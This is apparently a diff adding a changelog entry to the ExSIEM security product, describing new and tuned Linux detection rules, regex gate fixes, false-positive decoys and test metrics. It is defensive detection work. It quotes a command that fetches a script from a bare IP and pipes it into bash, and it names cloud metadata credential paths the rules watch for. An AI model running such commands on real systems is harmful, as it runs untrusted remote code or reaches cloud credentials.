@@ -3,6 +3,107 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.1383.0] - 2026-10-12
+
+### Detection — the Linux server path
+
+Fourteen real Linux records — auditd `EXECVE` and `PATH`, sshd, systemd — were probed
+against the whole rule library before anything was touched. Most of the ground was
+already covered: sudoers edits, SUID bits, `LD_PRELOAD`, cron, bash-history clearing and
+root SSH logins all fired. Six things came out of it.
+
+- **A script downloaded and piped straight into a shell is now read at all.**
+  `curl -s http://203.0.113.9/p.sh | bash` reached **nothing**: the download-cradle rules
+  are all PowerShell, the curl rule beside them is about outbound upload, and the only
+  other pipe-to-shell reader is scoped inside a crontab line. For the commonest way a
+  Linux server is taken over there was no rule, so there is now one — and it reads the
+  *source*, not just the pipe. Plain HTTP means anyone on the path chooses what runs and a
+  bare IP means no name was ever registered; `https://get.docker.com | sh` and
+  `https://sh.rustup.rs | sh` are how those products document their own installation and
+  are deliberately not alerted on.
+
+- **A package manager is not the attacker.** `dpkg` creating
+  `/etc/systemd/system/node_exporter.service` raised a HIGH titled *Malicious Systemd
+  Service Unit Created* — which means every `apt upgrade` produced a burst of them. The
+  rule now excludes the package managers and config-management agents by name. Writing a
+  unit by hand with `tee`, or enabling one with `systemctl`, still fires.
+
+- **A Linux command no longer raises a Windows alert.** `Windows Service Installed
+  (7045)`, described as Windows EventID 7045/4697, carried a `systemctl … enable … --now`
+  branch. On a real auditd record it fired alongside `Systemd Service Persistence on
+  Linux`, which is named for that event and reads the same command. The branch is gone
+  from the Windows rule.
+
+- **`authorized_keys` is now read in the shape auditd actually writes.** The rule wanted
+  an append, a syscall number or a key blob; an audit file watch emits a `PATH` record
+  whose verb is the *process* — `exe="/usr/bin/vi"`. That shape is read now, and the two
+  records that produce it legitimately are not: Ansible deploying a key, and sshd reading
+  the file on every key-based login.
+
+- **Two rules fired on an instance asking its own name.** `curl -s
+  http://169.254.169.254/latest/meta-data/instance-id` — what cloud-init does at boot and
+  every monitoring agent does on a cycle — raised *Cloud Instance Metadata Service (IMDS)
+  Abuse* **100 times out of 100** on the clean corpus, and *Server-Side Request Forgery*
+  beside it, at two severities. Both now require a credential-bearing path
+  (`security-credentials`, `latest/api/token`, GCP's `instance/service-accounts`), which
+  is the only order a URL can be written in. One benign decoy found both.
+
+### A shape check that was stricter than the engine
+
+Eleven assertions across the 92x/93x security gates asked `isSafeRegexShape("(?i)" + p)`
+— re-adding the inline flag that the engine's `safeRegex` strips *before* asking the same
+question. On the Windows service rule the two answers disagreed: `(?i)` is itself a
+`(…)`, so with it prefixed the pattern opens with three consecutive groups and the ReDoS
+shape gate refuses `(\([^)]+\)){3,}`. The gate reported a live rule as silently skipped;
+a probe confirmed it fires on 7045, 4697 and `sc create`. Every one of the eleven passed,
+so nothing was wrongly cleared — but each was a trap for whoever next widened one of
+those rules. They now ask exactly what the engine asks. A source pin in the same gate had
+failed for an unrelated reason worth recording: `RegExp.prototype.source` escapes `/` to
+`\/`, so a pin for `latest/api/token` did not match the pattern that contains it.
+
+### A decoy for one rule caught another
+
+`Abnormal Data Access Volume by User` read `type=PATH … name=` — any auditd PATH record
+with a filename. A PATH record is written for every watched operation, not a read:
+creates, renames, chmods, config management walking `/etc`. The rule groups by user and
+auditd reports root as one user, so every root-run record on the box fell into a single
+bucket, and a hundred of anything root did in an hour raised a HIGH titled *Abnormal Data
+Access Volume Detected*. On a server with an audit watch on `/etc` or `/home` that is a
+continuous alert. The threshold bench found it on the Ansible decoy written for the
+authorized-keys rule, not by anyone reading this rule.
+
+The auditd branch now requires the named file to look like data — an office, archive,
+image, mail-store, database or text extension — which is what "data access volume" means
+and what the share record the rule was rewritten for carries:
+`/srv/share/customers/row_0441.pdf`. The Windows 4663 branch and the smbd/object-read
+branches are untouched. A pin in the same gate read a fixed 3,000-character window from
+the rule's name and failed the moment the rule gained a comment, which measures prose
+length rather than the threshold it claims to protect; it now slices to the rule's own
+fields.
+
+### Measured
+
+Gate **12,972/0**, every claim of this batch shown red by reverting or widening it
+(**18/18** mutation trials). Efficacy **1468/1468**. False-positive rate **0.00%** over
+**100,300** clean events, with nine new decoys (vendor installers over HTTPS, rustup, a
+plain curl fetch, a pipe into `grep`, an instance reading its own id, Ansible and sshd on
+`authorized_keys`, a dpkg-installed unit, an auditd path watch). Threshold bench **0**
+clean firings, down from **1**, with its three `policy` alerts unchanged. Multiplicity
+**1.39** over **1,334** detected techniques. Ledger: 1,305 rules, PROVEN **784**,
+UNTESTED 518, dead 0, noisy 0. Parser universe 1,695/0; prose-chain ratchet 283; tsc
+clean. README and `docs/DESIGN-PARTNERS.md` counts recomputed: 1,319 detection rules,
+1,246 out-of-box correlation rules, 1,304 enabled on a fresh install.
+
+Recorded rather than fixed: the ledger now marks `APT Staging Directory Usage` as
+accumulating on benign traffic, because the `curl … -o /tmp/app.tar.gz` decoy matches "an
+archive in a world-writable directory". It needs ten DISTINCT staged archives per host in
+thirty minutes and the decoy supplies one, so it cannot fire — and that rule's own
+comment already weighs the trade ("ten distinct ones on a host is collection; ten temp
+files is Tuesday").
+
+Not exercised here: Docker, a live database beyond the local test cluster, and any real
+provider key. Everything above was measured on this machine against the shipped corpus.
+
 ## [2.1382.0] - 2026-10-12
 
 ### Fixed
